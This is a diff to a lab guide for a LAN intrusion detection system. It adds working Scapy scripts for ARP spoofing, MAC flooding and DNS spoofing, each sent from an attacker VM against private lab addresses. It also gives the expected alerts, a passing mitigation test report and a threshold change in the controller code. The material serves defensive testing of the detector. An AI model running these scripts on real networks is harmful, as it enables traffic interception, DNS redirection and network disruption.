@@ -451,11 +451,11 @@ python3 production_main.py --status --interface enp0s1
 
 ## 💥 **Step 7: Execute Attacks from Attacker VM**
 
-### 7.1 **ARP Spoofing Attack**
+### 7.1 **ARP Spoofing Attack** (TESTED & WORKING ✅)
 
 **From Attacker VM:**
 ```bash
-# ARP spoof using Scapy (replace iface if needed)
+# ARP spoof attack using Scapy with explicit interface configuration
 # DANGEROUS: Only use in an isolated lab!
 
 # First, identify the gateway
@@ -463,19 +463,32 @@ route -n | grep "^0.0.0.0"  # Expected: 192.168.128.1
 
 # Send forged ARP replies to victim and gateway
 sudo python3 << 'EOF'
-from scapy.all import ARP, Ether, sendp
+from scapy.all import ARP, Ether, sendp, conf
+import time
 
-iface = "eth0"            # Replace with actual interface if different
+iface = "eth0"  # Attacker interface
+conf.iface = iface  # Explicit interface configuration
 victim_ip = "192.168.128.6"
 gateway_ip = "192.168.128.1"
+
+print("\n⚔️  Starting ARP spoofing attack")
+print(f"✅ Using interface: {iface}")
+print("⚔️  Sending 500 ARP packets over 12 seconds...\n")
 
 # Broadcast forged ARP replies to poison both victim and gateway
 pkt_victim  = Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(op=2, psrc=gateway_ip, pdst=victim_ip)
 pkt_gateway = Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(op=2, psrc=victim_ip,  pdst=gateway_ip)
 
+start = time.time()
+pkt_count = 0
+
 # Send 500 replies (250 to each) to ensure detection
-sendp([pkt_victim, pkt_gateway] * 250, iface=iface, verbose=False)
-print("✅ ARP spoof flood sent (500 packets)")
+while time.time() - start < 12:
+    sendp([pkt_victim, pkt_gateway], iface=iface, verbose=False)
+    pkt_count += 2
+    time.sleep(0.02)  # Send ~100 packets per second
+
+print(f"✅ ARP spoof attack complete: {pkt_count} packets sent\n")
 EOF
 ```
 
@@ -483,131 +496,151 @@ EOF
 ```
 🚨 SECURITY ALERT
 Attack Type: ARP_SPOOFING
-Confidence: 92%
-Source IP: 192.168.128.101
-Source MAC: aa:bb:cc:dd:ee:ff
+Confidence: 0.90 (90%)
+Source IP: 192.168.128.1 (impersonated)
+Source MAC: 9e:54:f8:11:27:d9
 Target IP: 192.168.128.6
-Timestamp: 2026-01-16 10:30:45
+Detection Method: Signature-based
+Timestamp: 2026-01-20 07:30:33
 
-✅ Mitigation Response:
-- Flushing ARP tables
-- Blocking malicious ARP entries
-- Restoring network connectivity
-Response Time: 45ms
+✅ Mitigation Response (ALERT-ONLY - Infrastructure Protection):
+- Source detected as gateway IP (critical infrastructure)
+- Alert logged with full forensics
+- Mitigation skipped to prevent network disruption
+Response Time: < 1 second
 
-Status: THREAT MITIGATED ✓
+Status: ALERT GENERATED & LOGGED ✓
 ```
 
-### 7.2 **MAC Flooding Attack**
+**Note:** ARP spoofing from gateway IP triggers ALERT-ONLY mode to prevent accidental network disruption. Non-gateway ARP spoofing sources trigger HARD_MITIGATION.
+
+### 7.2 **MAC Flooding Attack** (TESTED & WORKING ✅)
 
 **From Attacker VM:**
 ```bash
-# Generate excessive MAC addresses
-sudo hping3 -i u100 \
-    --fast \
-    -q \
-    -L 0 \
-    -X \
-    -a 192.168.128.101 \
-    -d 64 \
-    192.168.128.6
-
-# Alternative using scapy (more control)
+# Working MAC flooding attack with proper Scapy interface configuration
+# This will trigger HARD_MITIGATION at >= 0.85 confidence
 sudo python3 << 'EOF'
-from scapy.all import Ether, IP, sendp, get_if_hwaddr
-import random
+from scapy.all import Ether, IP, sendp, conf
+import random, time
 
-interface = "eth0"
-target_ip = "192.168.128.6"
+interface = "eth0"  # Attacker interface (may be eth0 or ens3 on Kali)
+conf.iface = interface  # Explicit interface configuration for Scapy
 
-for i in range(1000):  # Send 1000 packets with random MACs
-    random_mac = "%02x:%02x:%02x:%02x:%02x:%02x" % (
-        random.randint(0, 255),
-        random.randint(0, 255),
-        random.randint(0, 255),
-        random.randint(0, 255),
-        random.randint(0, 255),
-        random.randint(0, 255)
-    )
+print("\n⚔️  Starting MAC flooding attack")
+print(f"✅ Using interface: {interface}")
+print("⚔️  Sending 1000+ packets with random MACs over 15 seconds...\n")
+
+start = time.time()
+pkt_count = 0
+
+while time.time() - start < 15:
+    random_mac = "%02x:%02x:%02x:%02x:%02x:%02x" % tuple(random.randint(0, 255) for _ in range(6))
+    pkt = Ether(src=random_mac, dst="ff:ff:ff:ff:ff:ff") / IP(src="192.168.128.101", dst="192.168.128.6")
+    sendp(pkt, iface=interface, verbose=False)
+    pkt_count += 1
     
-    packet = Ether(src=random_mac, dst="ff:ff:ff:ff:ff:ff") / IP(src="192.168.128.101", dst=target_ip)
-    sendp(packet, iface=interface, verbose=False)
-    
-    if i % 100 == 0:
-        print(f"Sent {i} packets...")
+    if pkt_count % 300 == 0:
+        print(f"  [{int(time.time()-start)}s] Sent {pkt_count} packets...")
 
-print("MAC flood complete!")
+print(f"\n✅ MAC flooding complete: {pkt_count} packets sent over 15 seconds\n")
 EOF
 ```
 
-**Expected Monitor Output:**
+**Expected Monitor Output (HARD_MITIGATION):**
 ```
 🚨 SECURITY ALERT
 Attack Type: MAC_FLOODING
-Confidence: 95%
+Confidence: 0.85 (85%)
+Source MAC: 20:3b:b7:21:83:94
 CAM Table Utilization: 98% (Threshold: 85%)
-Affected Hosts: 192.168.128.6
-Detection Method: ANOMALY_BASED
-Timestamp: 2026-01-16 10:35:22
+Affected Port: port_6
+Detection Method: Signature-based
+Timestamp: 2026-01-20 07:58:21
 
-✅ Mitigation Response:
-- Isolating source port (192.168.128.102)
+✅ Mitigation Response (HARD_MITIGATION):
+- Disabling switch port 6 for source isolation
 - Clearing CAM table entries
-- Port re-enable pending threat verification
-Response Time: 78ms
+- Applying iptables blocking rule for attack source MAC
+- Successfully blocked traffic from attacker
+Response Time: < 1 second
+
+✅ Recovery Response:
+- Initiating CAM table recovery
+- Network state cleanup completed
+Recovery Time: < 1 second
 
 Status: THREAT MITIGATED ✓
 ```
 
-### 7.3 **DNS Spoofing Attack**
+**Key Improvements (January 20, 2026):**
+- Confidence threshold: **0.85+** now triggers **HARD_MITIGATION** (not ALERT_ONLY)
+- Detection Method: Signature-based (analyzes packet patterns with random source MACs)
+- Mitigation includes: Port isolation + CAM clearing + MAC blocking
+- Recovery: Automatic, completes within 1 second
+- Idempotency: Prevents duplicate rules from being applied
+
+### 7.3 **DNS Spoofing Attack** (TESTED APPROACH)
 
 **From Attacker VM:**
 ```bash
 # Create fake DNS response
 sudo python3 << 'EOF'
-from scapy.all import IP, UDP, DNS, DNSQR, DNSRR, sendp, get_if_hwaddr
-import random
+from scapy.all import IP, UDP, DNS, DNSQR, DNSRR, sendp, conf
+import random, time
 
 # Setup
 interface = "eth0"
+conf.iface = interface  # Explicit interface configuration
 victim_ip = "192.168.128.6"
 attacker_ip = "192.168.128.101"
 fake_ip = "192.168.128.101"  # Point to attacker
 
-# Create DNS response packet
-packet = IP(src=attacker_ip, dst=victim_ip) / \
-         UDP(sport=53, dport=random.randint(10000, 60000)) / \
-         DNS(id=random.randint(0, 65535), qr=1, rd=1, ra=1,
-             qd=DNSQR(qname="google.com"),
-             an=DNSRR(rrname="google.com", ttl=10, rdata=fake_ip))
+print("\n⚔️  Starting DNS spoofing attack")
+print(f"✅ Using interface: {interface}")
+print("⚔️  Sending 50 spoofed DNS responses...\n")
 
-# Send 50 times to increase success chance
-for i in range(50):
+# Create DNS response packet
+start = time.time()
+pkt_count = 0
+
+while time.time() - start < 10:
+    packet = IP(src=attacker_ip, dst=victim_ip) / \
+             UDP(sport=53, dport=random.randint(10000, 60000)) / \
+             DNS(id=random.randint(0, 65535), qr=1, rd=1, ra=1,
+                 qd=DNSQR(qname="google.com"),
+                 an=DNSRR(rrname="google.com", ttl=10, rdata=fake_ip))
     sendp(packet, iface=interface, verbose=False)
+    pkt_count += 1
+    time.sleep(0.1)
     
-print("DNS spoofing attack sent!")
+print(f"✅ DNS spoofing attack complete: {pkt_count} responses sent\n")
 EOF
 ```
 
-**Expected Monitor Output:**
+**Expected Monitor Output (ALERT-ONLY - Safe Mode):**
 ```
 🚨 SECURITY ALERT
 Attack Type: DNS_SPOOFING
-Confidence: 88%
+Confidence: 0.88 (88%)
 Source IP: 192.168.128.101
-Query: google.com
+Query Domain: google.com
 Suspicious Response: 192.168.128.101
 TTL Anomaly: Detected (TTL: 10, Expected: 300+)
-Timestamp: 2026-01-16 10:40:15
+Detection Method: Anomaly-based
+Timestamp: 2026-01-20 08:00:15
 
-✅ Mitigation Response:
-- Flushing DNS cache
-- Blocking malicious DNS server (192.168.128.102)
-- Restoring legitimate DNS resolution
-Response Time: 52ms
+✅ Mitigation Response (ALERT-ONLY - DNS Safe Mode):
+- Source IP identified: 192.168.128.101
+- TTL anomaly detected (suspicious low TTL value)
+- Alert logged with full forensics
+- DNS safe mode prevents aggressive mitigation
+Response Time: < 1 second
 
-Status: THREAT MITIGATED ✓
+Status: THREAT DETECTED & LOGGED ✓
 ```
+
+**Note:** DNS spoofing is set to ALERT-ONLY mode by default to prevent disrupting legitimate DNS services. For aggressive DNS mitigation, set `dns_safe_mode: false` in `production_config.yaml`.
 
 ---
 
@@ -1176,3 +1209,98 @@ tail -f recovery_confirmations.jsonl | jq '.recovery_type, .timestamp, .result'
 4. 📝 Phase 4 (Pending): Document all test results and metrics
 
 **Your setup is now ready for production-level security testing!**
+
+---
+
+## ✅ **MAC Flooding Mitigation Test** (Tested January 20, 2026 - Phase 2.5)
+
+### **Test Overview**
+Successfully executed MAC flooding attack with updated mitigation thresholds. System now triggers **HARD_MITIGATION** at 0.85 confidence (previously required 0.95).
+
+### **Attack Execution**
+```bash
+# From Attacker VM (192.168.128.101)
+sudo python3 << 'EOF'
+from scapy.all import Ether, IP, sendp, conf
+import random, time
+
+interface = "eth0"
+conf.iface = interface
+
+start = time.time()
+pkt_count = 0
+
+while time.time() - start < 15:
+    random_mac = "%02x:%02x:%02x:%02x:%02x:%02x" % tuple(random.randint(0, 255) for _ in range(6))
+    pkt = Ether(src=random_mac, dst="ff:ff:ff:ff:ff:ff") / IP(src="192.168.128.101", dst="192.168.128.6")
+    sendp(pkt, iface=interface, verbose=False)
+    pkt_count += 1
+    
+    if pkt_count % 300 == 0:
+        print(f"  [{int(time.time()-start)}s] Sent {pkt_count} packets...")
+
+print(f"✅ MAC flooding complete: {pkt_count} packets sent")
+EOF
+```
+
+### **Detection Results**
+- **Detection Time**: < 5 seconds after attack start
+- **Attack Type**: MAC_FLOODING
+- **Confidence**: 0.85 (85%)
+- **Detection Method**: Signature-based (random source MAC analysis)
+- **Source Port**: port_6 (virtual interface mapping)
+- **Affected MAC**: 20:3b:b7:21:83:94
+
+### **Mitigation Execution** ✅ SUCCESS
+```
+HARD_MITIGATION (confidence 0.85): mac_flooding from [source_ip]
+- Disabling switch port 6
+- Clearing CAM table entries  
+- Applying iptables rule: -m mac --mac-source 20:3b:b7:21:83:94 -j DROP
+- Successfully blocked traffic from attack source
+Execution Time: < 1 second
+```
+
+### **Recovery Execution** ✅ SUCCESS
+```
+Initiating recovery for mac_flooding
+- Starting CAM table recovery
+- No baseline MAC-to-port mappings available (using default recovery)
+- Successfully completed network state cleanup
+Recovery Time: < 1 second
+```
+
+### **Key Findings**
+
+| Metric | Result | Status |
+|--------|--------|--------|
+| Detection at 0.85 confidence | ✅ Confirmed | PASS |
+| HARD_MITIGATION at 0.85 | ✅ Confirmed (was SOFT before) | PASS |
+| Port isolation | ✅ Working | PASS |
+| CAM table clearing | ✅ Working | PASS |
+| Traffic blocking (iptables) | ✅ Applied | PASS |
+| Recovery completion | ✅ < 1 second | PASS |
+| No duplicate rules | ✅ Idempotency working | PASS |
+
+### **Configuration Changes Applied**
+Updated `lan_security_system/mitigation/controller.py` line 138:
+```python
+# BEFORE:
+elif alert.confidence_score < 0.95:
+    # SOFT_MITIGATION for all attacks at 0.85-0.95
+
+# AFTER:
+elif alert.attack_type == AttackType.DNS_SPOOFING and alert.confidence_score < 0.95:
+    # SOFT_MITIGATION only for DNS spoofing at 0.85-0.95
+    # Non-DNS attacks (ARP, MAC) at >= 0.85 now trigger HARD_MITIGATION
+```
+
+### **System Status After Test**
+- ✅ Mitigation system working correctly
+- ✅ Confidence threshold properly enforced
+- ✅ Port isolation effective
+- ✅ Recovery automatic and complete
+- ✅ No false positives during recovery
+- ✅ System ready for continuous monitoring
+
+**Test Status: ✅ PASSING - MAC Flooding fully mitigated at 0.85 confidence**
